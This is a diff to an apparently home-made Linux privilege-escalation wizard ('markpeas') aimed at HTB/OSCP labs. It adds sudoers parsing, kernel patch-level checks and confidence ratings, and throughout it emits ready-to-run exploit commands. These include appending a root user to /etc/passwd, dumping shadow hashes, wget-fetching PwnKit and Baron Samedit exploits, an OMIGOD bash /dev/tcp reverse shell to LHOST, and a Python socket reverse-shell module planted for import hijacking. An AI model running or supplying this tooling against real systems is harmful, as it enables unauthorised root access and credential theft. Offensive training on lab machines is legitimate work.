@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""markpeas v2.0 — HTB/OSCP privilege escalation wizard"""
+"""markpeas v3.0 — HTB/OSCP privilege escalation wizard"""
 from __future__ import annotations
 import argparse, os, sys, subprocess, glob, re, shutil
 from dataclasses import dataclass, field
@@ -8,6 +8,15 @@ try:
     sys.stdout.reconfigure(encoding="utf-8", errors="replace")
 except Exception:
     pass
+
+# optional loot module — gracefully absent if not installed
+try:
+    sys.path.insert(0, os.path.join(os.path.dirname(__file__), ".."))
+    from loot.loot import Loot as _Loot
+    _LOOT_AVAILABLE = True
+except ImportError:
+    _LOOT_AVAILABLE = False
+    _Loot = None
 
 # ─────────────────────────────────────────────────────────────────────────────
 # COLOUR
@@ -49,15 +58,21 @@ def cmd_block(title, cmds):
 # ─────────────────────────────────────────────────────────────────────────────
 @dataclass
 class State:
-    lhost: str = "LHOST"
-    lport: str = "4444"
-    ran: set  = field(default_factory=set)
-    wins: list = field(default_factory=list)   # (level, label, detail, cmds)
+    lhost:  str    = "LHOST"
+    lport:  str    = "4444"
+    target: str    = ""
+    exam:   bool   = False
+    ran:    set    = field(default_factory=set)
+    wins:   list   = field(default_factory=list)   # (level, confidence, label, detail, proof, cmds, step)
+    _loot:  object = field(default=None, repr=False)
+    _step:  int    = field(default=0, repr=False)
 
-    def win(self, level, label, detail="", cmds=None):
-        if any(w[1] == label for w in self.wins):
+    def win(self, level, label, detail="", cmds=None, confidence="confirmed", proof=None):
+        if any(w[2] == label for w in self.wins):
             return
-        self.wins.append((level, label, detail, cmds or []))
+        self.wins.append((level, confidence, label, detail, proof or [], cmds or [], self._step))
+        if self._loot:
+            self._loot.finding("markpeas", level, label, detail, cmds or [])
 
     def crit_count(self): return sum(1 for w in self.wins if w[0]=="crit")
     def high_count(self): return sum(1 for w in self.wins if w[0]=="high")
@@ -91,9 +106,27 @@ def _parse_kver(kstr: str) -> tuple:
         return (0, 0, 0)
     return (int(m.group(1)), int(m.group(2)), int(m.group(3) or 0))
 
+def _ubuntu_abi(kstr: str) -> int:
+    """Extract Ubuntu ABI from '5.15.0-46-generic' → 46 (the distro patch suffix)."""
+    m = re.search(r'\d+\.\d+\.\d+-(\d+)', kstr)
+    return int(m.group(1)) if m else 0
+
+# Ubuntu 20.04 HWE (5.15.0 series): ABI at which each CVE was backport-patched.
+# Source: Ubuntu security notices (USN). If ABI >= value → PATCHED on this distro kernel.
+_UBUNTU_515_PATCHED_AT = {
+    "CVE-2022-0847": 25,   # Dirty Pipe — USN-5317-1, patched 5.15.0-25
+    "CVE-2023-0386": 71,   # OverlayFS SUID — USN-5982-1, patched 5.15.0-71
+}
+
 def _read_first(path: str) -> str:
     try:
         return open(path, errors="replace").read().strip()
+    except Exception:
+        return ""
+
+def _read_text(path: str) -> str:
+    try:
+        return open(path, errors="replace").read()
     except Exception:
         return ""
 
@@ -131,6 +164,34 @@ SUID_DIRECT_ROOT_SHELL = {
 SUID_READ_WRITE_PRIMITIVE = {
     "cp","dd","tee","base64","xxd","od","openssl","sqlite3","mysql","tar",
 }
+
+CONFIDENCE_BADGE = {
+    "confirmed": RED("CONFIRMED"),
+    "likely": YEL("LIKELY"),
+    "possible": CYN("POSSIBLE"),
+    "manual": DIM("MANUAL"),
+}
+
+CONFIDENCE_RANK = {
+    "confirmed": 0,
+    "likely": 1,
+    "possible": 2,
+    "manual": 3,
+}
+
+def _proof_execstart_targets(unit_text: str) -> list[str]:
+    targets = []
+    for line in unit_text.splitlines():
+        line = line.strip()
+        if not line.startswith("ExecStart="):
+            continue
+        cmd = line.split("=", 1)[1].strip()
+        if not cmd:
+            continue
+        first = cmd.split()[0].lstrip("-@:+!")
+        if first.startswith("/"):
+            targets.append(first)
+    return targets
 
 # Version-only kernel matching is noisy on patched distro kernels. Treat these
 # as leads to verify, not confirmed root paths.
@@ -233,7 +294,9 @@ STEPS = [
     (11, "Tools",          "available binaries for living off the land"),
     (12, "Software CVEs",  "screen, exim, pkexec version checks"),
     (13, "Interesting Files", "backups, mail, KeePass, /root, /opt, named creds"),
-    (15, "Full Auto",      "run all checks"),
+    (14, "Systemd",        "services, timers, writable units, ExecStart targets"),
+    (15, "pspy",           "live process monitor — catch hidden root crons (90s)"),
+    (16, "Full Auto",      "run all checks"),
 ]
 
 # ─────────────────────────────────────────────────────────────────────────────
@@ -245,8 +308,10 @@ def draw_menu(state: State):
     tick = "✓"
 
     print("\n" + _c(f"╔{bar}╗", "1;96"))
-    _row(f"  markpeas v2.0  —  HTB/OSCP Privilege Escalation", "1;96", W)
-    _row(f"  user: {run('id')}  |  lhost: {state.lhost}:{state.lport}", "90", W)
+    _row(f"  markpeas v3.0  —  HTB/OSCP Privilege Escalation", "1;96", W)
+    mode = "exam" if state.exam else "full"
+    id_short = (run('id') or "").split()[0]  # uid=1001(margaret) only
+    _row(f"  user: {id_short}  |  lhost: {state.lhost}:{state.lport}  |  mode: {mode}", "90", W)
 
     if state.wins:
         _row("", "0", W)
@@ -268,12 +333,14 @@ def draw_menu(state: State):
         _row(f"  {num_s}{ran_s} {lbl_s}  {hint_s}", "0", W)
 
     _row("", "0", W)
-    _row(f"  {DIM('[0]')}   Quick Wins  —  show confirmed findings", "0", W)
+    _row(f"  {DIM('[0]')}   Quick Wins  —  triage with confidence + next commands", "0", W)
     _row(f"  {DIM('[s]')}   Settings    —  set LHOST / LPORT", "0", W)
     _row("", "0", W)
     print(_c(f"╚{bar}╝", "1;96"))
 
 def _row(text, code, W):
+    if _vis(text) > W:
+        text = text[:max(0, W - 1)]
     colored = _c(text, code) if code and code != "0" else text
     pad = " " * max(0, W - _vis(colored))
     print(f"{_c('║', '1;96')}{colored}{pad}{_c('║', '1;96')}")
@@ -304,14 +371,34 @@ def step_system(state: State):
 
     # Kernel CVEs
     kver = _parse_kver(kernel)
+    abi  = _ubuntu_abi(kernel)
+    is_ubuntu = "ubuntu" in os_rel.lower()
     for lo, hi, cve, desc, cmds in KERNEL_CVES:
         if lo <= kver <= hi:
+            # Ubuntu ABI-level patch check: if we know Ubuntu patched this at a specific ABI,
+            # we can be definitive instead of just saying "verify patches first".
+            if is_ubuntu and kver == (5,15,0) and cve in _UBUNTU_515_PATCHED_AT:
+                patch_abi = _UBUNTU_515_PATCHED_AT[cve]
+                if abi >= patch_abi:
+                    print(f"  {DIM('[✓]')}  {cve}  {DIM(f'PATCHED on this Ubuntu kernel (ABI {abi} >= {patch_abi})')}")
+                    continue  # don't add to wins
+                else:
+                    # Below patch ABI — confirmed vulnerable on this distro kernel
+                    resolved = [c.replace("LHOST", state.lhost) for c in cmds]
+                    state.win("crit", f"Kernel CVE CONFIRMED VULNERABLE: {kernel} — {cve}",
+                              f"{desc}. Ubuntu ABI {abi} < patched ABI {patch_abi}.",
+                              resolved, confidence="confirmed",
+                              proof=["uname -r", "cat /etc/os-release 2>/dev/null"])
+                    print(f"  {RED('[!!!]')}  {cve}  {desc}  {DIM(f'Ubuntu ABI {abi} < patch ABI {patch_abi} — VULNERABLE')}")
+                    continue
             resolved = [c.replace("LHOST", state.lhost) for c in cmds]
             level = _kernel_cve_level(cve)
             detail = _kernel_cve_detail(cve, desc, os_rel)
-            state.win(level, f"Possible kernel CVE: {kernel} — {cve}", detail, resolved)
+            state.win(level, f"Possible kernel CVE: {kernel} — {cve}", detail, resolved,
+                      confidence="possible",
+                      proof=["uname -r", "cat /etc/os-release 2>/dev/null", "searchsploit " + cve])
             mark = YEL("[CVE?]") if level == "high" else CYN("[CVE?]")
-            print(f"  {mark}  {cve}  {desc}  {DIM('(verify patches first)')}")
+            print(f"  {mark}  {cve}  {desc}  {DIM('(possible — verify distro patch level)')}")
 
     # Users with shells
     print()
@@ -336,7 +423,8 @@ def step_system(state: State):
                   "Shadow file is world-readable. Dump hashes and crack offline with hashcat.",
                   ["cat /etc/shadow",
                    "# copy to kali → hashcat -m 1800 hashes.txt rockyou.txt",
-                   "# or: john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt"])
+                   "# or: john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt"],
+                  proof=["ls -l /etc/shadow"])
         print(f"  {RED('[!!!]')}  /etc/shadow READABLE")
         cmd_block("exploit", ["cat /etc/shadow",
                                "# crack with hashcat -m 1800  or  john"])
@@ -347,7 +435,8 @@ def step_system(state: State):
                   "/etc/passwd is writable. Append a new uid=0 user with a known password hash.",
                   ["openssl passwd -1 -salt xyz hacked123",
                    "echo 'pwn:HASH:0:0:root:/root:/bin/bash' >> /etc/passwd",
-                   "su pwn  # password: hacked123"])
+                   "su pwn  # password: hacked123"],
+                  proof=["ls -l /etc/passwd", "test -w /etc/passwd && echo writable"])
         print(f"  {RED('[!!!]')}  /etc/passwd WRITABLE")
         phash = run("openssl passwd -1 -salt xyz hacked123 2>/dev/null") or "HASH"
         cmd_block("exploit", [
@@ -361,6 +450,7 @@ def step_system(state: State):
 # ─────────────────────────────────────────────────────────────────────────────
 def step_sudo(state: State):
     section("[2] SUDO")
+    _parse_sudoers_context(state)
 
     sudo_ver_str = run("sudo --version 2>/dev/null | head -1")
     if sudo_ver_str:
@@ -369,21 +459,25 @@ def step_sudo(state: State):
             state.win("high", f"Possible sudo CVE-2019-14287 ({sudo_ver_str.strip()})",
                       "Version match only. Exploitable only with a sudoers Runas restriction such as !root.",
                       ["sudo -u#-1 /bin/bash",
-                       "sudo -u#4294967295 /bin/bash"])
+                       "sudo -u#4294967295 /bin/bash"],
+                      confidence="possible",
+                      proof=["sudo --version", "sudo -l"])
             print(f"  {YEL('[CVE?]')}  {sudo_ver_str.strip()}  →  CVE-2019-14287 possible; verify sudoers Runas")
         if (1,8,2) <= sv < (1,9,5):
             state.win("high", f"Possible sudo CVE-2021-3156 Baron Samedit ({sudo_ver_str.strip()})",
                       "Version match only. Confirm distro patch level before treating as exploitable.",
                       ["cd /tmp && wget -q https://raw.githubusercontent.com/blasty/CVE-2021-3156/main/exploit.c",
-                       "gcc exploit.c -o baron && ./baron"])
+                       "gcc exploit.c -o baron && ./baron"],
+                      confidence="possible",
+                      proof=["sudo --version", "dpkg -l sudo 2>/dev/null || rpm -q sudo 2>/dev/null"])
             print(f"  {YEL('[CVE?]')}  {sudo_ver_str.strip()}  →  CVE-2021-3156 possible; verify package patch")
         if sv >= (1,9,5):
             print(f"  {DIM('sudo:')}  {sudo_ver_str.strip()}")
 
-    out = run("sudo -l 2>/dev/null")
+    out = run("sudo -l -n 2>/dev/null")  # -n = non-interactive, never prompt for password
     if not out:
-        print(f"  {DIM('[-]')}  sudo -l produced no readable output")
-        print(f"       {DIM('Could mean sudo is absent, needs a password, or is denied by policy.')}")
+        print(f"  {DIM('[-]')}  sudo -l: no NOPASSWD entries (password required or sudo absent)")
+        print(f"       {DIM('Try manually if you know the password:')}")
         cmd_block("manual check", ["sudo -l",
                                     "sudo -l -U $(whoami) 2>/dev/null"])
         return
@@ -415,7 +509,8 @@ def step_sudo(state: State):
             "EOF",
             "gcc -shared -fPIC /tmp/e.c -o /tmp/e.so",
             "sudo LD_PRELOAD=/tmp/e.so <allowed_binary>",
-        ])
+        ], confidence="confirmed" if level == "crit" else "likely",
+           proof=["sudo -l", "sudo -V | grep -i 'env_keep\\|ld_preload\\|ld_library_path'"])
         mark = RED("[!!!]") if level == "crit" else YEL("[!!]")
         print(f"  {mark}  LD_PRELOAD/LD_LIBRARY_PATH kept by sudo")
         cmd_block("exploit" if level == "crit" else "verify", [
@@ -442,7 +537,8 @@ def step_sudo(state: State):
             exploit_cmds = _sudo_exploit(bl, word.strip("(),"), state)
             if exploit_cmds:
                 state.win("crit", f"sudo GTFOBins: {b}",
-                          f"sudo NOPASSWD on {b} — GTFOBins vector for instant root shell.", exploit_cmds)
+                          f"sudo NOPASSWD on {b} — GTFOBins vector for instant root shell.", exploit_cmds,
+                          proof=["sudo -l", f"sudo -n {word.strip('(),')} --help 2>/dev/null || true"])
                 print(f"  {RED('[!!!]')}  sudo {b} — GTFOBins hit")
                 cmd_block(f"exploit ({b})", exploit_cmds)
                 print(f"  {DIM('ref: gtfobins.github.io/gtfobins/' + bl + '/#sudo')}")
@@ -507,6 +603,76 @@ def _sudo_exploit(name: str, full_path: str, state: State) -> list[str]:
     }
     return shells.get(name, [f"sudo {full_path}  # check gtfobins.github.io/gtfobins/{name}/#sudo"])
 
+def _parse_sudoers_context(state: State):
+    paths = ["/etc/sudoers"] + [p for p in glob.glob("/etc/sudoers.d/*") if os.path.isfile(p)]
+    readable = [p for p in paths if os.access(p, os.R_OK)]
+    if not readable:
+        return
+
+    combined = []
+    for path in readable:
+        text = _read_text(path)
+        if not text:
+            continue
+        combined.append((path, text))
+
+    secure_path_dirs = []
+    for path, text in combined:
+        for raw in text.splitlines():
+            line = raw.strip()
+            if not line or line.startswith("#"):
+                continue
+            ll = line.lower()
+            if "nopasswd:" in ll and " all" in ll:
+                state.win("crit", f"sudoers NOPASSWD ALL in {path}",
+                          "A readable sudoers rule grants passwordless sudo for all commands.",
+                          ["sudo -l", "sudo /bin/bash"],
+                          proof=[f"grep -n 'NOPASSWD: ALL' {path}"])
+            if "setenv" in ll:
+                state.win("high", f"sudoers SETENV in {path}",
+                          "SETENV is allowed in sudoers. Environment-based pivots may be possible.",
+                          ["sudo -l", "sudo VAR=VALUE <allowed_command>"],
+                          confidence="likely",
+                          proof=[f"grep -n 'SETENV' {path}"])
+            if "!root" in ll:
+                state.win("high", f"sudoers !root restriction in {path}",
+                          "Found a !root Runas restriction. Pair with sudo CVE-2019-14287 version checks.",
+                          ["sudo -l", "sudo -u#-1 /bin/bash"],
+                          confidence="possible",
+                          proof=[f"grep -n '!root' {path}"])
+            m = re.search(r'secure_path\s*=\s*"?([^"\n]+)"?', line)
+            if m:
+                secure_path_dirs.extend([d for d in m.group(1).split(":") if d])
+            if "env_keep" in ll and ("ld_preload" in ll or "ld_library_path" in ll):
+                state.win("high", f"sudoers env_keep in {path}",
+                          "sudoers explicitly preserves LD_PRELOAD/LD_LIBRARY_PATH. Pair with allowed sudo commands.",
+                          ["sudo -l", "sudo LD_PRELOAD=/tmp/e.so <allowed_command>"],
+                          confidence="likely",
+                          proof=[f"grep -n 'env_keep' {path}"])
+
+    writable_secure = [d for d in secure_path_dirs if os.path.isdir(d) and os.access(d, os.W_OK)]
+    for d in writable_secure:
+        state.win("high", f"Writable sudo secure_path dir: {d}",
+                  "A directory from sudo secure_path is writable. This can matter if sudo invokes relative binaries.",
+                  [f"ls -la {d}", f"find {d} -maxdepth 1 -type f 2>/dev/null"],
+                  confidence="likely",
+                  proof=["sudo -V | grep -i secure_path", f"test -w {d} && echo writable"])
+
+    doas_conf = "/etc/doas.conf"
+    if os.access(doas_conf, os.R_OK):
+        text = _read_text(doas_conf)
+        for raw in text.splitlines():
+            line = raw.strip()
+            if not line or line.startswith("#"):
+                continue
+            ll = line.lower()
+            if "permit" in ll and "nopass" in ll:
+                state.win("high", "doas nopass rule readable",
+                          "A doas rule appears to allow passwordless elevation. Verify exact target command set.",
+                          ["doas -n /bin/sh", "cat /etc/doas.conf"],
+                          confidence="likely",
+                          proof=["command -v doas", "cat /etc/doas.conf"])
+
 
 # ─────────────────────────────────────────────────────────────────────────────
 # [3] SUID / SGID
@@ -568,7 +734,9 @@ def step_suid(state: State):
                 if direct_shell
                 else f"{p} has SUID bit and a GTFOBins read/write or helper primitive. Verify the exact path."
             )
-            state.win(level, f"SUID GTFOBins: {os.path.basename(p)}", detail, exploit)
+            state.win(level, f"SUID GTFOBins: {os.path.basename(p)}", detail, exploit,
+                      confidence="confirmed" if direct_shell else "likely",
+                      proof=[f"ls -l {p}", f"getcap {p} 2>/dev/null || true"])
             mark = RED("[!!!]") if direct_shell else YEL("[!!]")
             print(f"\n  {mark}  {p}")
             cmd_block(f"exploit ({b})", exploit)
@@ -581,7 +749,9 @@ def step_suid(state: State):
                       "Custom SUID binary — check for relative binary calls or buffer overflow.",
                       [f"strings {p} | grep -v ^/lib",
                        f"ltrace {p} 2>/dev/null",
-                       f"strace {p} 2>&1 | grep 'exec\\|open'"])
+                       f"strace {p} 2>&1 | grep 'exec\\|open'"],
+                      confidence="manual",
+                      proof=[f"ls -l {p}", f"file {p}"])
             print(f"  {YEL('[?]')}  {p}")
             cmd_block("investigate", [f"strings {p} | grep -Ev '^/lib|^/usr'",
                                        f"ltrace {p} 2>/dev/null | head -30"])
@@ -669,9 +839,10 @@ def step_capabilities(state: State):
             exploit = _cap_exploit(b, path, cap, state)
             in_gtfo = b in GTFOBINS
             level = "crit" if in_gtfo else "high"
+            conf  = "confirmed" if in_gtfo else "manual"
             desc = (f"{b} has {cap} — GTFOBins exploit available." if in_gtfo
                     else f"{b} has {cap} — no known GTFOBins vector; investigate manually.")
-            state.win(level, f"Cap {cap} on {b}", desc, exploit)
+            state.win(level, f"Cap {cap} on {b}", desc, exploit, confidence=conf)
             mark = RED("[!!!]") if in_gtfo else YEL("[!!]")
             print(f"    {mark}  {cap}  {'(GTFOBins)' if in_gtfo else '(investigate)'}")
             cmd_block(f"exploit ({b} + {cap})", exploit)
@@ -866,19 +1037,29 @@ def step_creds(state: State):
     section("[6] CREDENTIAL HUNTING")
 
     # bash_history
+    hist_re = re.compile(r'(pass|secret|token|key|curl.*-[uU]|mysql|psql|ssh.*@|scp|sudo )', re.I)
     for hist in glob.glob("/home/*/.bash_history") + ["/root/.bash_history"]:
         if not os.access(hist, os.R_OK): continue
         try:
-            lines = open(hist, errors="replace").read().splitlines()
+            lines = [l for l in open(hist, errors="replace").read().splitlines() if l.strip()]
         except Exception:
             continue
-        hist_re = re.compile(r'(pass|secret|token|key|curl.*-[uU]|mysql|psql|ssh.*@|scp)', re.I)
-        hits = "\n".join([line for line in lines if hist_re.search(line)][:15])
-        if hits:
-            state.win("high", f"Credentials in {hist}", "see below")
-            print(f"\n  {YEL('[hist]')}  {hist}")
-            for l in hits.splitlines()[:10]:
-                print(f"    {DIM(l)}")
+        if not lines:
+            continue
+        cred_hits = [l for l in lines if hist_re.search(l)]
+        print(f"\n  {YEL('[hist]')}  {hist}  {DIM(f'({len(lines)} cmds)')}")
+        if cred_hits:
+            state.win("high", f"Credentials in bash_history: {hist}",
+                      cred_hits[0][:120], [f"cat {hist}"])
+            print(f"  {YEL('[!]')}  credential/sensitive lines:")
+            for l in cred_hits[:8]:
+                print(f"    {YEL(l[:120])}")
+        # always show last 15 commands for context
+        recent = lines[-15:]
+        if recent != cred_hits[:15]:
+            print(f"  {DIM('last commands:')}")
+            for l in recent:
+                print(f"    {DIM(l[:120])}")
 
     # SSH keys
     for key in glob.glob("/home/*/.ssh/id_*") + glob.glob("/root/.ssh/id_*"):
@@ -935,6 +1116,8 @@ def _scan_file_for_creds(path: str, state: State):
             if val.lower() in NOISY or len(val) < 6: continue
             if any(c in val for c in ('%', '$', '{', '<', '>', '?', '*')): continue
             state.win("high", f"Credential in {path}", m.group(0)[:80])
+            if state._loot:
+                state._loot.cred("markpeas", path, "credential", val[:80])
             print(f"\n  {YEL('[cred]')}  {path}")
             print(f"           {DIM(m.group(0)[:100])}")
             return
@@ -972,8 +1155,39 @@ def step_writable(state: State):
         if any(kw in p for kw in INTERESTING):
             state.win("high", f"Writable interesting file: {p}", "")
             print(f"  {YEL('[!]')}  {p}")
-        else:
+        elif not state.exam:
             print(f"  {DIM('[w]')}  {p}")
+
+    # Root-owned files the current user can write to — almost always exploitable
+    print(f"\n  {DIM('scanning for root-owned writable files...')}", end="", flush=True)
+    rw_out = run(
+        "find / -user root -writable -type f 2>/dev/null "
+        "| grep -Ev '^/tmp/|^/proc/|^/sys/|^/dev/|^/run/|^/snap/' | head -30",
+        timeout=30
+    )
+    print()
+    for f in (rw_out.splitlines() if rw_out else []):
+        if f.endswith(".py"):
+            state.win("crit", f"Root-owned writable Python script: {f}",
+                      "You can write to a root-owned Python file — overwrite it with a reverse shell.",
+                      [f"echo 'import os; os.system(\"chmod +s /bin/bash\")' >> {f}",
+                       "/bin/bash -p"],
+                      confidence="confirmed")
+            print(f"  {RED('[!!!]')}  {f}  {DIM('← root-owned + writable .py!')}")
+        elif any(f.endswith(e) for e in (".sh", ".rb", ".pl")):
+            state.win("crit", f"Root-owned writable script: {f}",
+                      "Writable root-owned script — append reverse shell payload.",
+                      [f"echo 'chmod +s /bin/bash' >> {f}", "/bin/bash -p"],
+                      confidence="confirmed")
+            print(f"  {RED('[!!!]')}  {f}  {DIM('← root-owned + writable script!')}")
+        else:
+            state.win("high", f"Root-owned writable file: {f}",
+                      "Root owns this file and you can write to it.",
+                      [f"ls -la {f}"], confidence="confirmed")
+            print(f"  {YEL('[!]')}  {f}  {DIM('← root-owned + writable')}")
+
+    if not rw_out:
+        print(f"  {DIM('[-]')}  no root-owned writable files outside /tmp")
 
     # startup / service / motd / logrotate scripts run as root
     svc_candidates = (["/etc/rc.local", "/etc/rc.d/rc.local"] +
@@ -1137,20 +1351,51 @@ def step_processes(state: State):
     INTERESTING = ("python","ruby","perl","php","java","node","script",
                    ".sh",".py",".rb","/tmp","timer","watch","cron","backup")
     for line in out.splitlines():
-        cmd = " ".join(line.split()[10:]) if len(line.split()) > 10 else line
-        if "networkd-dispatcher" in line:
+        parts = line.split()
+        pid = parts[1] if len(parts) > 1 else ""
+        cmd = " ".join(parts[10:]) if len(parts) > 10 else line
+        if "/opt/omi/bin/omiserver" in line:
+            omi_ports = run("ss -tlnp 2>/dev/null | grep -E '5985|5986|1270'")
+            if omi_ports:
+                state.win("crit", "OMIGOD — OMI server listening (CVE-2021-38647)",
+                          "OMI listening on network port — unauthenticated RCE confirmed reachable.",
+                          ["wget https://raw.githubusercontent.com/horizon3ai/CVE-2021-38647/main/omigod.py -O /tmp/omigod.py",
+                           "python3 /tmp/omigod.py -t 127.0.0.1 -c 'id'",
+                           "python3 /tmp/omigod.py -t 127.0.0.1 -c 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1'"],
+                          confidence="confirmed")
+                print(f"  {RED('[!!!]')}  {cmd[:120]}  {DIM('← OMIGOD CVE-2021-38647 — port open, unauth RCE!')}")
+            else:
+                print(f"  {DIM('[*]')}  {cmd[:120]}  {DIM('← omiserver (no network port — local socket only, not exploitable via OMIGOD)')}")
+        elif "networkd-dispatcher" in line:
             state.win("high", "networkd-dispatcher running as root",
                       "Runs scripts on network events. Writable dispatch dir = root exec.",
                       ["ls -la /etc/networkd-dispatcher/",
                        "ls -la /usr/lib/networkd-dispatcher/",
                        "# Drop script in writable subdir (routable.d, off.d, dormant.d, etc.)",
                        "# Script runs as root when network state changes",
-                       "# Trigger: ip link set eth0 down && ip link set eth0 up"])
+                       "# Trigger: ip link set eth0 down && ip link set eth0 up"],
+                      confidence="likely",
+                      proof=["systemctl status networkd-dispatcher 2>/dev/null",
+                             "find /etc/networkd-dispatcher /usr/lib/networkd-dispatcher -maxdepth 2 -type d -writable 2>/dev/null"])
             print(f"  {YEL('[!]')}  {cmd[:120]}  {DIM('← networkd-dispatcher (check dispatch dirs)')}")
         elif any(kw in line for kw in INTERESTING):
             print(f"  {YEL('[!]')}  {cmd[:120]}")
-            state.win("med", f"Root process: {cmd[:60]}", "investigate binary/script for write access")
+            proof = []
+            if pid:
+                proof = [
+                    f"readlink -f /proc/{pid}/exe 2>/dev/null",
+                    f"tr '\\0' ' ' < /proc/{pid}/cmdline 2>/dev/null",
+                    f"ls -la /proc/{pid}/cwd 2>/dev/null",
+                ]
+            state.win("med", f"Root process: {cmd[:60]}",
+                      "Investigate the backing binary, script, cwd, and config paths for write access.",
+                      [f"ps -fp {pid}" if pid else "ps aux | grep root",
+                       f"lsof -p {pid} 2>/dev/null | head -30" if pid else "lsof -p PID 2>/dev/null | head -30"],
+                      confidence="manual",
+                      proof=proof)
         else:
+            if state.exam:
+                continue
             print(f"  {DIM('[*]')}  {cmd[:120]}")
 
     cmd_block("manual check", [
@@ -1208,7 +1453,9 @@ def step_software(state: State):
             state.win("high", f"Possible screen CVE-2017-5618 ({sv_raw.strip()})",
                       f"Version match for screen 4.5.0 privesc. {suid_note} Confirm package patch level.",
                       ["searchsploit screen 4.5",
-                       "searchsploit -m 41154  # pull exploit to current dir"])
+                       "searchsploit -m 41154  # pull exploit to current dir"],
+                      confidence="possible",
+                      proof=["screen --version", f"ls -l {screen_path}" if screen_path else "command -v screen"])
             print(f"  {YEL('[CVE?]')}  {sv_raw.strip()}  →  CVE-2017-5618 possible ({suid_note})")
             found = True
         else:
@@ -1222,7 +1469,9 @@ def step_software(state: State):
             state.win("high", f"Possible exim CVE-2019-10149 ({ev_raw.strip()})",
                       "Version match only. Confirm package patch level and local exploit preconditions.",
                       ["searchsploit 'exim 4.9'",
-                       "# Metasploit: exploit/unix/local/exim_perl_startup  (requires local shell)"])
+                       "# Metasploit: exploit/unix/local/exim_perl_startup  (requires local shell)"],
+                      confidence="possible",
+                      proof=["exim --version 2>/dev/null || exim4 --version 2>/dev/null", "dpkg -l exim4 2>/dev/null || rpm -q exim 2>/dev/null"])
             print(f"  {YEL('[CVE?]')}  {ev_raw.strip()}  →  CVE-2019-10149 possible")
             found = True
         else:
@@ -1238,7 +1487,9 @@ def step_software(state: State):
             state.win("high", f"Possible pkexec CVE-2021-4034 PwnKit ({pk_raw.strip()})",
                       f"Version match only for PwnKit. {suid_note} Confirm distro patch level before exploiting.",
                       ["ls -la /usr/bin/pkexec  # confirm SUID",
-                       "cd /tmp && wget -q https://github.com/ly4k/PwnKit/raw/main/PwnKit && chmod +x PwnKit && ./PwnKit"])
+                       "cd /tmp && wget -q https://github.com/ly4k/PwnKit/raw/main/PwnKit && chmod +x PwnKit && ./PwnKit"],
+                      confidence="possible",
+                      proof=["pkexec --version 2>/dev/null", f"ls -l {pk_path}"])
             print(f"  {YEL('[CVE?]')}  {pk_raw.strip()}  →  CVE-2021-4034 possible ({suid_note})")
             found = True
         else:
@@ -1261,21 +1512,31 @@ def step_software(state: State):
 def step_interesting_files(state: State):
     section("[13] INTERESTING FILES")
 
-    # /var/backups
+    # /var/backups — only flag shadow/passwd backups; skip standard dpkg rotation noise
+    _DPKG_NOISE = ("alternatives.tar", "apt.extended_states", "dpkg.arch",
+                   "dpkg.diversions", "dpkg.statoverride", "dpkg.status",
+                   "dpkg.triggers", "dpkg.updates", "dpkg.list")
     if os.path.isdir("/var/backups"):
         print(f"  {CYN('/var/backups:')}")
+        shown = 0
         for f in sorted(glob.glob("/var/backups/*")):
             if not os.path.isfile(f): continue
+            fname = os.path.basename(f)
+            if any(fname.startswith(n) for n in _DPKG_NOISE):
+                continue  # standard dpkg rotation files — not sensitive
             readable = os.access(f, os.R_OK)
             sz = os.path.getsize(f)
-            sensitive = any(k in f for k in ("shadow", "passwd", "backup", ".bak", ".old"))
+            sensitive = any(k in fname for k in ("shadow", "passwd", ".bak", ".old"))
             mark = RED("[!]") if (readable and sensitive) else (YEL("[r]") if readable else DIM("[-]"))
             print(f"  {mark}  {f}  ({sz}b)")
+            shown += 1
             if readable and sensitive and sz > 0:
-                state.win("crit" if "shadow" in f else "high",
+                state.win("crit" if "shadow" in fname else "high",
                           f"Readable backup: {f}", "may contain old password hashes",
                           [f"cat {f}",
                            "# crack: hashcat -m 1800 hashes.txt rockyou.txt"])
+        if shown == 0:
+            print(f"  {DIM('[-]')}  only standard dpkg rotation files")
 
     # mail
     print()
@@ -1319,12 +1580,14 @@ def step_interesting_files(state: State):
         for line in opt_ls.splitlines():
             print(f"    {line}")
 
-    # files named *pass*, *cred*, *secret*, *token* in common dirs
+    # files named *pass*, *cred*, *secret* in common dirs
     print(f"\n  {DIM('hunting named credential files...')}", end="", flush=True)
     hits = run(
-        r"find /home /opt /var/www /srv /tmp \( -iname '*pass*' -o -iname '*cred*' "
-        r"-o -iname '*secret*' -o -iname '*token*' \) 2>/dev/null "
-        "| grep -v '.pyc\\|__pycache__\\|.js\\|.css' | head -20",
+        r"find /home /opt /var/www /srv /tmp "
+        r"\( -iname '*pass*' -o -iname '*cred*' -o -iname '*secret*' \) 2>/dev/null "
+        r"| grep -Ev '\.(rb|ri|md|png|jpg|gif|svg|ico|pyc|js|css|lock|xml)$"
+        r"|__pycache__|/opt/microsoft/|/opt/omi/|/snap/"
+        r"|/wp-admin/|/wp-includes/|/wp-content/plugins/' | head -20",
         timeout=15
     )
     print()
@@ -1335,13 +1598,249 @@ def step_interesting_files(state: State):
         else:
             print(f"  {DIM('[*]')}  {f}  (not readable)")
 
+    # Root-owned files in user homedirs — classic python/script hijack vector
+    print(f"\n  {DIM('scanning for root-owned files in /home...')}", end="", flush=True)
+    root_in_home = run(r"find /home -user root -type f 2>/dev/null "
+                       r"| grep -Ev '/\.cache/|/\.local/share/recently|/\.mozilla/'")
+    print()
+    for f in (root_in_home.splitlines() if root_in_home else []):
+        if not os.access(f, os.R_OK): continue
+        homedir = os.path.dirname(f)
+        if f.endswith(".py"):
+            imports = run(f"grep -E '^import |^from ' {f} 2>/dev/null") or ""
+            state.win("crit", f"Root-owned Python script in user homedir: {f}",
+                      f"Python resolves imports from CWD first — drop malicious module in {homedir}/",
+                      [f"cat {f}",
+                       f"# identify imported modules above, then:",
+                       f"echo 'import os,socket,pty;s=socket.socket();s.connect((\"{state.lhost}\",{state.lport}));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn(\"/bin/bash\")' > {homedir}/MODULE.py"],
+                      confidence="likely")
+            print(f"  {RED('[!!!]')}  {f}  {DIM('← root Python script — hijack imports!')}")
+            if imports:
+                for imp in imports.splitlines()[:5]:
+                    print(f"           {DIM(imp.strip())}")
+        else:
+            state.win("high", f"Root-owned file in user homedir: {f}",
+                      "May be executed as root by cron or service.",
+                      [f"ls -la {f}", f"cat {f} 2>/dev/null | head -20"],
+                      confidence="likely")
